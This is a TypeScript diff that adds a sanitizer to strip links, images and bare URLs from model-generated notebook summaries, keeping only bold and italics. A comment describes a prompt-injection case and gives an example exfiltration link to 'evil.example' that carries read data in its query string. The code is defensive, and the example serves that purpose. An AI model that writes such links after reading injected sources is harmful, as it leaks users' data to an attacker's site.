@@ -136,3 +136,112 @@ export function sanitizeMarkdown(markdown: string): string {
   }
   return sanitizeOnce(text) === text ? text : text.replaceAll("![", "!\\[");
 }
+
+// Generated texts that may carry emphasis and nothing else (the notebook summary): a
+// model that read an injected source could write a link that carries what it read to
+// someone else's site (`[Read more](https://evil.example/?d=…)`), and the renderer reads
+// GFM, where a bare URL is a link too.
+
+// What can open inline syntax within one line; the rest of Markdown's syntax characters
+// only count at the start of a line (below) or across lines.
+const INLINE_SPECIAL = /[\\`*_[\]<~]/g;
+// The start of a line that would make it a heading, quote, list item or rule.
+const BLOCK_START = /^(?:[#>+=-]|\d+[.)])/;
+
+const BLOCKS = new Set([
+  "paragraph",
+  "heading",
+  "list",
+  "listItem",
+  "blockquote",
+  "code",
+  "table",
+  "tableRow",
+  "tableCell",
+  "thematicBreak",
+]);
+
+function parse(markdown: string): Root {
+  return fromMarkdown(markdown, {
+    extensions: [gfm()],
+    mdastExtensions: [gfmFromMarkdown()],
+  });
+}
+
+function textOf(node: Nodes): string {
+  if ("value" in node) return node.value;
+  if (node.type === "image" || node.type === "imageReference") return node.alt ?? "";
+  return "children" in node ? (node.children as Nodes[]).map(textOf).join("") : "";
+}
+
+function render(node: Nodes): string {
+  switch (node.type) {
+    case "text":
+    case "inlineCode":
+    case "code":
+    case "html":
+      return node.value.replaceAll(INLINE_SPECIAL, "\\$&");
+    case "image":
+    case "imageReference":
+      return (node.alt ?? "").replaceAll(INLINE_SPECIAL, "\\$&");
+    case "strong":
+    case "emphasis": {
+      const inner = node.children.map(render).join("").trim();
+      if (inner === "") return "";
+      const marker = node.type === "strong" ? "**" : "*";
+      return `${marker}${inner}${marker}`;
+    }
+    case "break":
+      return " ";
+    case "definition":
+    case "footnoteReference":
+    case "footnoteDefinition":
+      return "";
+    default: {
+      // Links keep their text; blocks (paragraphs, headings, lists, tables) their content,
+      // a space between two blocks.
+      if (!("children" in node)) return "";
+      const children = node.children as Nodes[];
+      const blocks = children.some((child) => BLOCKS.has(child.type));
+      return children.map(render).join(blocks ? " " : "");
+    }
+  }
+}
+
+// A code span shows its text as it is and is never a link.
+function codeSpan(text: string): string {
+  const longest = Math.max(0, ...[...text.matchAll(/`+/g)].map((run) => run[0].length));
+  const fence = "`".repeat(longest + 1);
+  const pad = text.startsWith("`") || text.endsWith("`") ? " " : "";
+  return `${fence}${pad}${text}${pad}${fence}`;
+}
+
+/**
+ * One line of Markdown with bold and italics only: links become their text, images their
+ * alt text, everything else its text, escaped; a bare URL or email address (GFM reads it
+ * as a link) becomes a code span.
+ */
+export function inlineEmphasisOnly(markdown: string): string {
+  let text = render(parse(markdown)).replaceAll(/\s+/g, " ").trim();
+  if (BLOCK_START.test(text)) text = text.replace(/[^\d]/, "\\$&");
+  // Escapes don't stop GFM's literal links (`https\://` still is one): what is still a link
+  // goes into a code span, whose content is never parsed.
+  const edits: { start: number; end: number; text: string }[] = [];
+  const stack: Nodes[] = [parse(text)];
+  while (stack.length > 0) {
+    const node = stack.pop()!;
+    if (node.type === "link") {
+      const range = offsets(node);
+      // A literal's text is its source, with the escapes added above: they go again.
+      const shown = textOf(node).replaceAll(/\\([\\`*_[\]<~])/g, "$1");
+      if (range) edits.push({ ...range, text: codeSpan(shown) });
+      continue;
+    }
+    if ("children" in node) stack.push(...(node.children as Nodes[]));
+  }
+  edits.sort((a, b) => b.start - a.start);
+  for (const edit of edits) {
+    text = text.slice(0, edit.start) + edit.text + text.slice(edit.end);
+  }
+  return text;
+}
